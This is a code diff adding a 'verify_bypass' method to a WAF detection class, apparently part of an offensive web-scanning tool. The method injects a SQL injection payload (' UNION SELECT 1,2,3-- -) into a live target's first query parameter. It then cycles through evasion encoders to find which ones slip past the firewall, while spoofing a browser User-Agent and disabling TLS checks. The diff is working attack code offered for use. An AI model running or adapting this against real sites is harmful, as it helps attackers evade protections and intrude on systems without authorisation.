@@ -810,3 +810,111 @@ class WAFDetector:
         if info.risk_level == "medium":
             return "yellow"
         return "green"
+
+    async def verify_bypass(self, url: str, waf_name: str,
+                             session: aiohttp.ClientSession = None) -> dict:
+        """v5.0: Actively test WAF bypass encoders against a live target.
+        
+        Sends a known-blocked payload (SELECT 1), then tries each encoder
+        to see which ones pass through the WAF.
+        
+        Returns dict:
+            {
+                'waf': str,
+                'blocked_payload': str,
+                'working_encoders': [int, ...],  # indices into get_bypass_encoders()
+                'working_techniques': [str, ...],
+                'bypass_confirmed': bool,
+            }
+        """
+        import aiohttp as _aio
+        
+        result = {
+            'waf': waf_name,
+            'blocked_payload': None,
+            'working_encoders': [],
+            'working_techniques': [],
+            'bypass_confirmed': False,
+        }
+        
+        _own_session = session is None
+        if _own_session:
+            session = _aio.ClientSession(
+                timeout=_aio.ClientTimeout(total=self.timeout),
+                headers={"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36"}
+            )
+        
+        try:
+            # Step 1: Verify the WAF blocks a known-bad payload
+            from urllib.parse import urlparse, parse_qs, urlencode, urlunparse
+            parsed = urlparse(url)
+            params = parse_qs(parsed.query, keep_blank_values=True)
+            if not params:
+                return result
+            
+            # Pick first parameter
+            first_param = list(params.keys())[0]
+            
+            blocked_payload = "' UNION SELECT 1,2,3-- -"
+            result['blocked_payload'] = blocked_payload
+            
+            # Build test URL with blocked payload
+            test_params = {k: v[0] if isinstance(v, list) else v for k, v in params.items()}
+            test_params[first_param] = str(test_params[first_param]) + blocked_payload
+            test_qs = urlencode(test_params)
+            test_url = urlunparse(parsed._replace(query=test_qs))
+            
+            # Send blocked payload
+            blocked_status = None
+            blocked_body_len = 0
+            try:
+                async with session.get(test_url, ssl=False, allow_redirects=True) as resp:
+                    blocked_status = resp.status
+                    blocked_body = await resp.text(errors='ignore')
+                    blocked_body_len = len(blocked_body)
+            except Exception:
+                return result
+            
+            # If the WAF didn't block it (2xx), the payload already works
+            if blocked_status and 200 <= blocked_status < 300:
+                result['bypass_confirmed'] = True
+                result['working_techniques'].append('direct')
+                return result
+            
+            # Step 2: Try each encoder and see if it gets through
+            encoders = self.get_bypass_encoders(waf_name)
+            for idx, encoder in enumerate(encoders):
+                try:
+                    encoded_payload = encoder(blocked_payload)
+                    enc_params = {k: v[0] if isinstance(v, list) else v for k, v in params.items()}
+                    enc_params[first_param] = str(enc_params[first_param]) + encoded_payload
+                    enc_qs = urlencode(enc_params)
+                    enc_url = urlunparse(parsed._replace(query=enc_qs))
+                    
+                    async with session.get(enc_url, ssl=False, allow_redirects=True) as resp:
+                        enc_status = resp.status
+                        enc_body = await resp.text(errors='ignore')
+                    
+                    # Bypass confirmed if: status changed from 403/block to 200, 
+                    # or body length changed significantly (WAF page vs app page)
+                    if (200 <= enc_status < 300 and blocked_status >= 400):
+                        result['working_encoders'].append(idx)
+                        result['bypass_confirmed'] = True
+                        logger.info(f"[WAF] Bypass #{idx} works for {waf_name} on {url[:60]}")
+                    elif (enc_status == blocked_status and 
+                          abs(len(enc_body) - blocked_body_len) > 100):
+                        # Same status but very different body — possible bypass
+                        result['working_encoders'].append(idx)
+                        result['bypass_confirmed'] = True
+                except Exception:
+                    continue
+            
+            # Step 3: Test technique preferences
+            techniques = self.get_preferred_techniques(waf_name)
+            result['working_techniques'] = techniques
+            
+        finally:
+            if _own_session:
+                await session.close()
+        
+        return result
